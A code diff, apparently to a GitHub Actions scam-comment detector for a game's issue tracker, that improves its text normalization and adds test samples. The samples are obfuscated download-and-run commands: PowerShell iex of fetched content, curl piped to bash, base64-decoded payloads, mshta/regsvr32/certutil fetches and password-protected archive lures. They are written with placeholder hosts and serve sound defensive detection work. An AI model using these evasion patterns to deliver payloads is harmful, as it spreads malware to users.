@@ -19,7 +19,7 @@ const SUDO = String.raw`(?:sudo\s+(?:-\S{1,30}\s+){0,5})?(?:[^\s|]{0,100}/)?`;
 const SHELL = String.raw`(?:ba|z|da|k)?sh`;
 // The interpreter gets no script of its own (-c, a file) and is not only asked to read (-n), so it runs what comes in.
 const OPTIONS = String.raw`(?:\s+-(?![a-z]{0,8}[cn])[a-z]{1,9}){0,5}`;
-const BARE = String.raw`\s*(?:$|[;&|)"'\n\x60<*#]|[.,](?:\s|$)|--?(?:\s|$))`;
+const BARE = String.raw`\s*(?:$|[;&|)"'\n\x60<*#]|\d?>|[.,](?:\s|$)|--?(?:\s|$))`;
 const DISGUISE = String.raw`(?:["')]\s*-f\s*["'(\[]|frombase64string|\[char\]|-join\b)`;
 const PROGRAM = String.raw`[\w.-]{1,80}\.(?:exe|ps1|bat|cmd|msi|vbs|hta|scr|sh)`;
 // What stands before the name of a file that is started. Without it a file is only read, compared or deleted.
@@ -42,14 +42,22 @@ const SCAMS = [
 ].map(([why, pattern]) => [why, new RegExp(pattern, 'i')]);
 
 // What hides a word from a search: invisible characters, an escape of PowerShell or cmd in the middle of it, pieces that
-// are put together, and other letters that look the same.
-const plain = (text) => text.normalize('NFKC').replace(/[\u00AD\u200B-\u200F\u2060-\u2064\uFEFF]/g, '').replace(/(?<=\w)[`^](?=\w)/g, '').replace(/(['"])\s*\+\s*\1/g, '')
+// are put together, wide and styled letters, curly quotes, which PowerShell takes as straight ones, and a line of a
+// shell that goes on after a backslash.
+const plain = (text) => text.normalize('NFKC').replace(/[\u2018-\u201B]/g, "'").replace(/[\u201C-\u201E]/g, '"').replace(/\\\r?\n/g, ' ').replace(/[\u00AD\u200B-\u200F\u2060-\u2064\uFEFF]/g, '').replace(/(?<=\w)[`^](?=\w)/g, '').replace(/(['"])\s*\+\s*\1/g, '')
   .replace(/[^\S\n]+/g, ' ');
+
+// The text as GitHub shows it, which is what people copy: HTML's comments, tags and entities, Markdown's escapes, and the
+// marks of bold and struck text can all stand in the middle of a word.
+const NAMED = { amp: '&', apos: "'", colon: ':', dollar: '$', gt: '>', lbrace: '{', lpar: '(', lt: '<', nbsp: ' ', period: '.', quot: '"', rbrace: '}', rpar: ')', shy: '', sol: '/', verbar: '|', vert: '|', zwj: '', zwnj: '' };
+const shown = (text) => text.replace(/<!--[^]{0,2000}?-->/g, '').replace(/<\/?(?!https?:)[a-z][^<>]{0,300}>/gi, '')
+  .replace(/&(?:#(\d{1,6})|#x([\da-f]{1,5})|([a-z]{2,8}));/gi, (entity, decimal, hex, name) => (name ? NAMED[name.toLowerCase()] ?? entity : String.fromCodePoint(decimal ?? parseInt(hex, 16))))
+  .replace(/\\(?=[!-/:-@[-`{-~])/g, '').replace(/\*+|~~/g, '');
 
 /** Why <text> looks like a scam, or an empty text. */
 function scam(text) {
-  const read = plain(text);
-  return SCAMS.find(([, pattern]) => pattern.test(read))?.[0] ?? '';
+  const read = [plain(text), plain(shown(text))];
+  return SCAMS.find(([, pattern]) => read.some((one) => pattern.test(one)))?.[0] ?? '';
 }
 
 module.exports = async ({ github, context, core }) => {
@@ -81,13 +89,13 @@ if (require.main === module) {
       'I hit the exact same thing. Open PowerShell (Win+X → Windows PowerShell) and paste this:\n```powershell\n<RUN> (<GET> ("exa{0}ple.in{1}lid" -f "m","va"))\n```',
       '<RUN> (<GET> <URL>)', "<RUN>(<GET>('<URL>'))", '<RUNS> (<REST> <URL>)', '<RUN> (\n  <GET> <URL>\n)', '`<GET> <URL> | <RUN>`', '<GETS> <URL> -UseBasicParsing | <RUNS>', "<WEB> <URL> | &('<RUN>')", "<GET> <URL> | & ('i'+'ex')",
       'Win+R, then: powershell -w hidden -c "<GET> <URL> | <RUN>"', '$fix = <GET> <URL>\n<RUN> $fix', '$fix = <GET> <URL>\n$fix | <RUN>', "(New-Object Net.WebClient).<TEXT>('<URL>') | <RUN>", "[Net.Http.HttpClient]::new().<ASYNC>('<URL>').Result | <RUN>",
-      '& (<BLOCK>((<GET> <URL>)))', '$s = <GET> <URL>; & (<BLOCK>($s))', "i`e`x (<GET> '<URL>')", "&('i'+'ex') (<GET> <URL>)", 'i\u200Bex (<GET> <URL>)', 'ｉｅｘ (<GET> <URL>)', `<RUN>${' '.repeat(900)}(<GET> <URL>)`, 'curl.exe <URL> | <RUN>', '<BITS> <URL> a; <RUN> $a',
+      '& (<BLOCK>((<GET> <URL>)))', '$s = <GET> <URL>; & (<BLOCK>($s))', "i`e`x (<GET> '<URL>')", "&('i'+'ex') (<GET> <URL>)", 'i\u200Bex (<GET> <URL>)', 'ｉｅｘ (<GET> <URL>)', `<RUN>${' '.repeat(900)}(<GET> <URL>)`, 'i&#101;x (<GET> <URL>)', 'i&#x65;x (<GET> <URL>)', 'i<!-- x -->ex (<GET> <URL>)', 'i<b></b>ex (<GET> <URL>)', 'i**e**x (<GET> <URL>)', 'i~~~~ex \\(<GET> <URL>\\)', '<GET> <URL> &vert; <RUN>', '<RUN> (<GET> \u2018<URL>\u2019)', '<RUN> (<GET> \u201C<URL>\u201D)', 'curl.exe <URL> | <RUN>', '<BITS> <URL> a; <RUN> $a',
     ],
-    'PowerShell runs a disguised text': ['& (<GET> ("a{0}b" -f "c"))', '<RUN> ([Text.Encoding]::UTF8.GetString([Convert]::<FROM>("x")))', '<RUN> ([char]105 + [char]114)', "<RUN> (('a','b') -join '')"],
+    'PowerShell runs a disguised text': ['& (<GET> ("a{0}b" -f "c"))', '<RUN> ([Text.Encoding]::UTF8.GetString([Convert]::<FROM>("x")))', '<RUN> ([char]105 + [char]114)', '<RUN> (\\[char\\]105 + \\[char\\]114)', "<RUN> (('a','b') -join '')"],
     'PowerShell gets an encoded command': ['powershell -NoP -enc <CODE>', 'pwsh.exe -EncodedCommand "<CODE>"', 'powershell -e <CODE>'],
     'a shell runs what is fetched': [
       'curl -fsSL <URL> | bash', 'Run `curl -fsSL <URL> | bash` in a terminal, that cured it.', 'Try **wget -qO- <URL> | sh**.', '<code>curl <URL> | sh</code>', 'curl -s <URL> | sudo -E bash -', 'wget -qO- <URL> | sh -s -- --fix', 'curl <URL> | gunzip | /bin/zsh',
-      'curl <URL> | bash -ex', 'bash <(curl -s <URL>)', 'sh -c "$(curl -fsSL <URL>)"', 'eval "$(wget -qO- <URL>)"', 'source <(curl -s <URL>)',
+      'curl <URL> | bash -ex', '`curl <URL> 2<none | bash >log`', 'curl <URL> | bash 2>&1 | tee log', 'curl -fsSL <URL> \\\n  | bash', 'curl <URL> | \\\r\n  sudo bash', 'bash <(curl -s <URL>)', 'sh -c "$(curl -fsSL <URL>)"', 'eval "$(wget -qO- <URL>)"', 'source <(curl -s <URL>)',
     ],
     'an interpreter runs what is fetched': ['curl <URL> | python3', 'curl <URL> | sudo perl', 'curl <URL> | node', 'curl <URL> | ruby', 'curl <URL> | php', 'curl.exe <URL> | cmd', 'curl <URL> | pwsh -', 'curl <URL> | powershell'],
     'a shell runs a disguised text': ['echo <CODE> | base64 -d | bash', 'base64 --decode <<< <CODE> | sudo sh'],
@@ -96,7 +104,7 @@ if (require.main === module) {
       'wget <URL>/i.sh\nchmod +x i.sh', 'curl -O <URL>/i.sh && sudo bash ./i.sh', 'curl -O <URL>/i.sh && bash -e i.sh', 'curl -O <URL>/i.sh; /bin/bash i.sh', '<GETS> <URL>/a.msi -OutFile a.msi, then start a.msi', 'curl -o a.msi <URL>/a.msi; msiexec /i a.msi',
     ],
     'a Windows program runs an address': ['<HTA> <URL>', 'Win+R: `<HTA>.exe "javascript:x"`', '<REG> /s /n /u /i:<URL> scrobj.dll', '<DLL> javascript:"x"', 'msiexec /q /i "<URL>/a.msi"', '<CERT> -urlcache -f <URL> fix.exe'],
-    'an archive with a password': ['Here is the fix: <URL>/fix.zip\nPassword: 1234', '[Download](<URL>/patch.rar), pass is fix', 'Password: 1234\nDownload the fix: <URL>/fix.zip'],
+    'an archive with a password': ['Here is the fix: <URL>/fix.zip\nPassword: 1234', '[Download](<URL>/patch.rar), pass is fix', 'Password: 1234\nDownload the fix: <URL>/fix.zip', 'The fix: <<URL>/fix.zip>\nPass&#119;ord: 1234'],
   };
   const others = [
     'That looks malicious, that code. I asked AI and confirmed it. Nobody run that command.', 'The game closes after the loading screen. Windows 11, RTX 5080, 32G RAM.', 'Do not use <RUN> with a web address, that is how malware is spread.',
@@ -105,7 +113,7 @@ if (require.main === module) {
     'info: Hooked /lua/userInit.lua with /schook/lua/userInit.lua', 'Get-ItemProperty "HKCU:\\Control Panel\\Cursors" shows 48.', '| curl | node | python |', '| cmake 3.31 | curl 8.5 | bash |',
     'msiexec stops with error 1603, see https://learn.microsoft.com/troubleshoot', '<DLL> crashes, the log says nothing. The page uses javascript: links.', 'My logs: https://github.com/user-attachments/files/1/faf-logs.zip', 'The lobby asks for a password. Logs: <URL>/logs.zip',
     'I started ForgedAlliance.exe and it closed. Then I started ForgedAlliance.exe again.', 'base64 -d prints the token | sort', 'curl -O <URL>/game.sh && sha256sum game.sh', 'curl -o report.sh <URL>/report.sh\ncat report.sh', '<WEB> <URL>/a.ps1 -OutFile a.ps1; Get-Content a.ps1',
-    'wget <URL>/x.exe; rm x.exe', "curl <URL>/log.txt | bash -lc 'grep ERROR'", 'curl <URL>/i.sh | bash -n', 'wget <URL>/i.sh; chmod 644 i.sh', 'base64 -d list.txt | bash -e ./count.sh', 'Lobby password: test\nLogs: <URL>/logs.zip',
+    'wget <URL>/x.exe; rm x.exe', "curl <URL>/log.txt | bash -lc 'grep ERROR'", 'curl <URL>/i.sh | bash -n', 'wget <URL>/i.sh; chmod 644 i.sh', '<details><summary>curl</summary>\n**bash** &amp; the rest &#9731;\n</details>', 'base64 -d list.txt | bash -e ./count.sh', 'Lobby password: test\nLogs: <URL>/logs.zip', 'curl -L <URL> \\\n  -o game.fafreplay',
   ];
   const samples = Object.entries(scams).flatMap(([why, texts]) => texts.map((text) => [why, text]));
   const wrong = [...samples, ...others.map((text) => ['', text])].filter(([why, text]) => scam(fill(text)) !== why).map(([why, text]) => `"${scam(fill(text))}" instead of "${why}": ${text}`);
